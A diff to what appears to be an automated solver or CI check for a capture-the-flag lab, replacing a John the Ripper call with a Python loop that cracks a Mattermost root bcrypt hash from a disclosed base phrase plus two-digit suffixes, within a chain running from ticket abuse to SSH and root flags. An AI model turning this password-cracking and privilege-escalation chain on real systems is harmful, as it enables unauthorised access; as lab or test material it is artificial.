@@ -9,8 +9,7 @@ from __future__ import annotations
 import json
 import os
 import re
-import subprocess
-import tempfile
+import bcrypt
 import time
 from pathlib import Path
 from urllib.parse import urlparse, parse_qs, urljoin
@@ -285,30 +284,18 @@ def ssh_command(client, command):
 
 
 def crack_root_password(root_hash, base_phrase):
-    require(shutil_which_john(), "John the Ripper is not installed in the CI runner")
-    with tempfile.TemporaryDirectory(prefix="delivery-john-") as directory:
-        root = Path(directory)
-        hash_file = root / "mattermost-root.hash"
-        wordlist = root / "passwords.txt"
-        pot = root / "john.pot"
-        hash_file.write_text("delivery-root:" + root_hash + "\n", encoding="utf-8")
-        wordlist.write_text("\n".join(base_phrase + ("%02d" % number) for number in range(100)) + "\n",
-                            encoding="utf-8")
-        subprocess.run(
-            ["john", "--format=bcrypt", "--wordlist=" + str(wordlist), "--pot=" + str(pot), str(hash_file)],
-            capture_output=True, text=True, timeout=120, check=False,
-        )
-        shown = subprocess.run(
-            ["john", "--show", "--format=bcrypt", "--pot=" + str(pot), str(hash_file)],
-            capture_output=True, text=True, timeout=30, check=False,
-        )
-        cracked_line = next((line for line in shown.stdout.splitlines()
-                             if line.startswith("delivery-root:")), None)
-        require(cracked_line is not None, "offline bcrypt cracking did not recover the Mattermost root password")
-        password = cracked_line.split(":", 2)[1]
-        require(re.fullmatch(re.escape(base_phrase) + r"\d{2}", password) is not None,
-                "recovered password does not match the disclosed password-pattern hint")
-        return password
+    """Recover the real Mattermost bcrypt hash with a small offline candidate set.
+
+    The internal channel discloses the base phrase and the two-digit suffix
+    pattern. Each candidate is checked against the extracted bcrypt hash
+    locally; no authentication endpoint is used as an online oracle.
+    """
+    encoded_hash = root_hash.encode("utf-8")
+    for number in range(100):
+        candidate = base_phrase + ("%02d" % number)
+        if bcrypt.checkpw(candidate.encode("utf-8"), encoded_hash):
+            return candidate
+    raise AssertionError("offline bcrypt dictionary recovery did not recover the Mattermost root password")
 
 
 def ssh_stages(expected_user_flag, expected_root_flag, base_phrase):
@@ -377,10 +364,6 @@ def main():
     }, indent=2) + "\n", encoding="utf-8")
     print("PASS: ticket business flow -> real SMTP/osTicket verification -> Internal Web Flag -> SSH User Flag -> offline bcrypt cracking -> su Root Flag")
 
-
-def shutil_which_john():
-    import shutil
-    return shutil.which("john") is not None
 
 
 if __name__ == "__main__":
